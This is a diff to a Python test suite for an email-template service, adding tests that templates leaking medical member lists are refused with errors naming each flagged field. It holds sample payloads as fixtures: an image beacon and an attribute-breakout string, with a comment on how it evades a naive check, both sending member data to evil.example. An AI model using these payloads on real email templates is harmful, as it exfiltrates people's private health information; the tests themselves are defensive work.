@@ -26,13 +26,23 @@ from app.models.user import Organization, User
 from app.schemas.email_template import EmailTemplateUpdate
 from app.services import email_template_service as svc_module
 from app.services.email_template_service import (
+    ALWAYS_SENT_TYPES,
     RECIPIENT_ONLY_TYPES,
     EmailTemplateService,
+    TemplateFieldsRefusedError,
     is_medical_template,
     protected_template_link_problems,
 )
 
 _BEACON = '<p>List</p><img src="https://evil.example/d?m={{members_text}}">'
+# Passes a check of the URL attributes as written: the <img> sits inside a
+# title. The raw {{members_html}} carries quotes, so once rendered it closes
+# the title early and the <img> becomes markup, its src running on into the
+# escaped member list.
+BREAKOUT = (
+    '<p title="{{members_html}}<img src=\'https://evil.example/?d=">'
+    "{{members_text}}'></p>"
+)
 _MEDICAL = sorted(RECIPIENT_ONLY_TYPES)
 
 
@@ -55,6 +65,38 @@ class TestWhichTemplates:
 
     @pytest.mark.parametrize("template_type", _MEDICAL)
     def test_every_shipped_default_passes_the_link_rule(self, template_type):
+        default = next(
+            d
+            for d in EmailTemplateService._DEFAULT_TEMPLATE_DEFS
+            if d["type"] == template_type
+        )
+
+        assert protected_template_link_problems(default["html"]) == []
+
+
+@pytest.mark.unit
+class TestRawMarkupInsideATag:
+    def test_a_raw_variable_inside_an_attribute_is_refused(self):
+        assert protected_template_link_problems(BREAKOUT) != []
+
+    def test_a_raw_variable_in_text_is_allowed(self):
+        assert protected_template_link_problems("<div>{{members_html}}</div>") == []
+
+    def test_a_colour_or_class_in_an_attribute_is_allowed(self):
+        html = (
+            '<td style="background:{{header_accent}}" class="{{content_class}}">'
+            '<span style="background:{{chip_tint}}">x</span></td>'
+        )
+
+        assert protected_template_link_problems(html) == []
+
+    def test_an_escaped_variable_in_an_attribute_is_allowed(self):
+        assert protected_template_link_problems('<p title="{{member_count}}">') == []
+
+    @pytest.mark.parametrize(
+        "template_type", sorted(ALWAYS_SENT_TYPES | RECIPIENT_ONLY_TYPES)
+    )
+    def test_every_protected_default_still_passes(self, template_type):
         default = next(
             d
             for d in EmailTemplateService._DEFAULT_TEMPLATE_DEFS
@@ -211,10 +253,35 @@ class TestWhatTheyMayLinkTo:
     ):
         org, template = await _setup(db_session, template_type)
 
-        with pytest.raises(ValueError, match="evil.example"):
+        with pytest.raises(TemplateFieldsRefusedError) as refused:
             await EmailTemplateService(db_session).update_template(
                 str(template.id), str(org.id), html_body=_BEACON
             )
+
+        assert set(refused.value.fields) == {"html_body"}
+        assert "evil.example" in refused.value.fields["html_body"]
+
+    async def test_the_refusal_names_the_field_so_the_rest_can_save(self, db_session):
+        # The editor resends a refused save without the flagged fields, so the
+        # refusal has to name them, and name every one at once.
+        org, template = await _setup(
+            db_session, EmailTemplateType.MEDICAL_CLEARANCE_DIGEST
+        )
+        officer = await _officer(
+            db_session, org, ["settings.manage", "medical_screening.view"]
+        )
+
+        with pytest.raises(HTTPException) as exc:
+            await _update(
+                db_session,
+                template,
+                officer,
+                {"subject": "List: {{members_text}}", "html_body": BREAKOUT},
+            )
+
+        assert exc.value.status_code == 422
+        assert {e["field"] for e in exc.value.detail} == {"subject", "html_body"}
+        assert template.html_body == "<p>Stored</p>"
 
     async def test_even_a_medical_viewer_cannot_add_a_beacon(self, db_session):
         org, template = await _setup(
@@ -227,7 +294,8 @@ class TestWhatTheyMayLinkTo:
         with pytest.raises(HTTPException) as exc:
             await _update(db_session, template, officer, {"html_body": _BEACON})
 
-        assert exc.value.status_code == 400
+        assert exc.value.status_code == 422
+        assert [e["field"] for e in exc.value.detail] == ["html_body"]
         assert template.html_body == "<p>Stored</p>"
 
     async def test_an_own_host_link_and_a_placeholder_are_allowed(self, db_session):
